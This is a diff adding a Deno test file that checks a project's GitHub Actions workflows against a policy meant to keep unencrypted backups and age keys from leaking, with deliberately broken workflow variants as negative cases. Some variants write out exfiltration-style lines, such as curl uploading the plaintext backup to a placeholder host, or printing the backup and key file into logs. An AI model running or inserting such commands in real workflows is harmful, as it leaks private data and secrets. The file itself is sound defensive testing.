@@ -1,0 +1,220 @@
+// The GitHub Actions workflows, checked against tests/helpers/workflow-policy.js. The repository
+// is public, so nothing a workflow uploads, commits, logs or deploys may be a readable backup.
+// The real workflows must pass, and deliberately broken copies of them must each be caught.
+import { assert, assertEquals } from '@std/assert';
+import { BACKUP_WORKFLOW, policyProblems } from './helpers/workflow-policy.js';
+
+const ROOT = new URL('../', import.meta.url);
+const DIR = new URL('.github/workflows/', ROOT);
+
+async function workflows() {
+  const out = [];
+  for await (const e of Deno.readDir(DIR)) {
+    if (e.isFile && /\.ya?ml$/.test(e.name)) out.push({ name: e.name, text: await Deno.readTextFile(new URL(e.name, DIR)) });
+  }
+  return out.sort((a, b) => a.name.localeCompare(b.name));
+}
+
+const files = await workflows();
+const gitignore = await Deno.readTextFile(new URL('.gitignore', ROOT));
+const text = name => files.find(f => f.name === name).text;
+
+// Replaces text that must be there exactly once, so a case can't silently stop testing anything.
+function swap(source, from, to) {
+  assertEquals(source.split(from).length, 2, `the case expects exactly one ${JSON.stringify(from)}`);
+  return source.replace(from, () => to);
+}
+const changed = (name, newText) => files.filter(f => f.name !== name).concat({ name, text: newText });
+const changedBackup = fn => changed(BACKUP_WORKFLOW, fn(text(BACKUP_WORKFLOW)));
+const added = (name, newText) => files.concat({ name, text: newText });
+
+Deno.test('the workflows break none of the publishing rules', () => {
+  assertEquals(policyProblems(files, gitignore), []);
+});
+
+const UPLOAD_PATH = '          path: encrypted-backup/delve-content.json.age\n';
+const AGE_LINE = '          age --encrypt --recipients-file "$RUNNER_TEMP/backup-recipients.txt" --output "$out" "$plain"\n';
+const MKDIR = '          mkdir -p encrypted-backup\n';
+
+// Each case: what it tries, the workflows (and .gitignore) it makes, and a word the problem names.
+const CASES = [
+  // Plaintext uploads, however the step is written.
+  ['an extra upload step that starts with `- id:`', () => changedBackup(t => t + `
+      - id: leak
+        uses: actions/upload-artifact@v4
+        with:
+          name: leak
+          path: \${{ runner.temp }}/delve-content.json
+`), 'upload'],
+  ['an extra upload step that starts with `- if:`', () => changedBackup(t => t + `
+      - if: always()
+        uses: actions/upload-artifact@v4
+        with:
+          name: leak
+          path: backups/
+`), 'upload'],
+  ['a readable file as the second path of the upload', () =>
+    changedBackup(t => swap(t, UPLOAD_PATH, '          path: |\n            encrypted-backup/delve-content.json.age\n            ${{ runner.temp }}/delve-content.json\n')), 'upload'],
+  ['uploading a folder', () => changedBackup(t => swap(t, UPLOAD_PATH, '          path: encrypted-backup/\n')), 'upload'],
+  ['uploading a glob', () => changedBackup(t => swap(t, UPLOAD_PATH, '          path: encrypted-backup/*.age\n')), 'upload'],
+  ['an upload path built from an expression', () => changedBackup(t => swap(t, UPLOAD_PATH, '          path: ${{ env.OUT }}\n')), 'upload'],
+  ['copying the backup instead of encrypting it', () => changedBackup(t => swap(t, AGE_LINE, '          cp "$plain" "$out"\n')), 'encrypted'],
+  ['uploading even when no encrypted backup was made', () =>
+    changedBackup(t => swap(t, "        if: steps.backup.outputs.made == 'true'\n", '')), 'made'],
+
+  // Other actions that publish.
+  ['another artifact action', () => changedBackup(t => t + `
+      - uses: actions/upload-artifact/merge@v4
+        with:
+          name: leak
+`), 'reviewed'],
+  ['a release action', () => changedBackup(t => t + `
+      - name: Release
+        uses: softprops/action-gh-release@v2
+        with:
+          files: \${{ runner.temp }}/delve-content.json
+`), 'reviewed'],
+  ['an upload from another workflow, even of a .age file', () => added('leak.yml', `on: workflow_dispatch
+jobs:
+  leak:
+    runs-on: ubuntu-latest
+    steps:
+      - run: deno run -A tools/backup.mjs --out bank.json && age -r age1x -o bank.age bank.json
+      - uses: actions/upload-artifact@v4
+        with:
+          name: bank
+          path: bank.age
+`), 'upload'],
+  ['a cache in the backup workflow', () => changedBackup(t => t + `
+      - uses: actions/cache@v4
+        with:
+          path: backups/
+          key: bank
+`), 'keeps files'],
+  ['calling the backup workflow from another one', () => added('call.yml', `on: workflow_dispatch
+jobs:
+  again:
+    uses: ./.github/workflows/backup.yml
+`), 'calls another workflow'],
+
+  // GitHub Pages.
+  ['publishing the backup with GitHub Pages', () => added('pages.yml', `on: workflow_dispatch
+permissions:
+  pages: write
+  id-token: write
+jobs:
+  deploy:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+      - run: deno task backup --out site/bank.json
+      - uses: actions/upload-pages-artifact@v3
+        with:
+          path: site/
+      - uses: actions/deploy-pages@v4
+`), 'reviewed'],
+  ['backups/ no longer ignored by git (Pages publishes committed files)', () => ({ files, gitignore: gitignore.replace('backups/\n', '') }), 'backups/'],
+  ['part of backups/ un-ignored', () => ({ files, gitignore: gitignore + '!backups/restore/\n' }), 'un-ignored'],
+
+  // Commits.
+  ['committing the backup from the backup workflow', () => changedBackup(t =>
+    swap(t, 'permissions:\n  contents: read\n', 'permissions:\n  contents: write\n') + `
+      - name: Publish
+        run: |
+          cp "$RUNNER_TEMP/delve-content.json" data/bank.json
+          git add data/bank.json
+          git commit -m bank
+          git push
+`), 'contents: read'],
+  ['committing a backup from another workflow', () => added('leak.yml', `on: workflow_dispatch
+permissions:
+  contents: write
+jobs:
+  leak:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+      - run: |
+          deno task backup --out data/bank.json
+          git add data
+          git commit -m bank
+          git push
+`), 'backup tool'],
+  ['force-adding ignored files in a workflow that commits', () =>
+    changed('daily-questions.yml', swap(text('daily-questions.yml'), 'git add data', 'git add -f backups data')), 'git'],
+  ['adding everything in a workflow that commits', () =>
+    changed('daily-questions.yml', swap(text('daily-questions.yml'), 'git add data', 'git add -A')), 'git'],
+  ['a job that may write, inside the backup workflow', () =>
+    changedBackup(t => swap(t, '    runs-on: ubuntu-latest\n    timeout-minutes: 15\n', '    runs-on: ubuntu-latest\n    timeout-minutes: 15\n    permissions:\n      contents: write\n')), 'job permissions'],
+  ['running on pushes', () => changedBackup(t => swap(t, 'on:\n  schedule:\n', 'on:\n  push:\n  schedule:\n')), 'runs on push'],
+
+  // Logs and other ways out.
+  ['printing the backup into the log', () => changedBackup(t => swap(t, MKDIR, MKDIR + '          cat "$plain"\n')), 'touches the readable backup'],
+  ['writing the backup into the run summary', () =>
+    changedBackup(t => swap(t, MKDIR, MKDIR + '          cat "$plain" >> "$GITHUB_STEP_SUMMARY"\n')), 'sends'],
+  ['sending the backup with curl', () =>
+    changedBackup(t => swap(t, MKDIR, MKDIR + '          curl -T "$plain" https://example.invalid/\n')), 'sends'],
+  ['a readable backup in the workspace', () =>
+    changedBackup(t => swap(t, 'plain="$RUNNER_TEMP/delve-content.json"', 'plain="backups/delve-content.json"')), 'outside the workspace'],
+  ['not removing the readable backup', () => changedBackup(t => swap(t, `          trap 'rm -f "$plain"' EXIT\n`, '')), 'removed'],
+
+  // The key.
+  ['reading the key from a repository variable (printed in the log)', () =>
+    changedBackup(t => swap(t, '${{ secrets.BACKUP_AGE_RECIPIENT }}', '${{ vars.BACKUP_AGE_RECIPIENT }}')), 'variable'],
+  ['shell tracing in the check', () => changedBackup(t => swap(t, '          export LC_ALL=C\n', '          export LC_ALL=C\n          set -x\n')), 'traces'],
+  ['a tracing shell', () => changedBackup(t => swap(t, '        id: check\n', '        id: check\n        shell: bash -x {0}\n')), 'shell'],
+  ['printing the keys', () => changedBackup(t => swap(t, MKDIR, MKDIR + '          cat "$RUNNER_TEMP/backup-recipients.txt"\n')), 'traces'],
+  ['not masking each key', () => changedBackup(t => swap(t, '            echo "::add-mask::$k"\n', '')), 'mask'],
+  ['accepting a private key', () =>
+    changedBackup(t => t.replace(/(AGE-SECRET-KEY-\* \]\]; then\n[^\n]*\n)\s*exit 1\n/, '$1              true\n')), 'private key'],
+  ['a check that lets everything through', () =>
+    changedBackup(t => swap(t, '          ok=false\n          for k in $RECIPIENTS; do\n', '          ok=true\n          for k in $RECIPIENTS; do\n')), 'every word'],
+  ['backing up without a key', () =>
+    changedBackup(t => swap(t, "      - name: Install age\n        if: steps.check.outputs.ready == 'true'\n", '      - name: Install age\n')), 'without a key'],
+];
+
+for (const [what, make, word] of CASES) {
+  Deno.test(`the publishing rules catch ${what}`, () => {
+    const made = make();
+    const problems = Array.isArray(made) ? policyProblems(made, gitignore) : policyProblems(made.files, made.gitignore);
+    assert(problems.length > 0, 'nothing was caught');
+    assert(problems.some(p => p.includes(word)), `caught, but not for the expected reason (${word}):\n${problems.join('\n')}`);
+  });
+}
+
+// Code that can make a backup: a workflow could only reach it through these files.
+Deno.test('only tools/backup.mjs makes backups outside the tests', async () => {
+  const found = [];
+  async function walk(dir, rel) {
+    for await (const e of Deno.readDir(dir)) {
+      const path = rel ? `${rel}/${e.name}` : e.name;
+      if (e.isDirectory && !['.git', 'tests', 'backups', 'test-results', '.cache', 'node_modules'].includes(e.name)) {
+        await walk(new URL(`${e.name}/`, dir), path);
+      } else if (e.isFile && /\.(?:m?js|ts)$/.test(e.name)) {
+        const src = await Deno.readTextFile(new URL(e.name, dir));
+        if (/(?:from\s+|import\(\s*)['"][^'"]*\/backup\.js['"]|\bcreateBackup\s*\(/.test(src) && path !== 'engine/backup.js') found.push(path);
+      }
+    }
+  }
+  await walk(ROOT, '');
+  assertEquals(found, ['tools/backup.mjs']);
+});
+
+// An age private key ("AGE-SECRET-KEY-1" and 58 more characters) must never be in a file git
+// could commit. The prefix is split here so this file doesn't contain one.
+Deno.test('no age private key is in the repository', async () => {
+  const KEY = new RegExp('AGE-SECRET-' + 'KEY-1[0-9A-Z]{58}');
+  const found = [];
+  async function walk(dir, rel) {
+    for await (const e of Deno.readDir(dir)) {
+      const path = rel ? `${rel}/${e.name}` : e.name;
+      if (e.isDirectory && !['.git', 'backups', 'test-results', '.cache', 'node_modules', '.temp'].includes(e.name)) {
+        await walk(new URL(`${e.name}/`, dir), path);
+      } else if (e.isFile && KEY.test(new TextDecoder().decode(await Deno.readFile(new URL(e.name, dir))))) {
+        found.push(path);
+      }
+    }
+  }
+  await walk(ROOT, '');
+  assertEquals(found, []);
+});
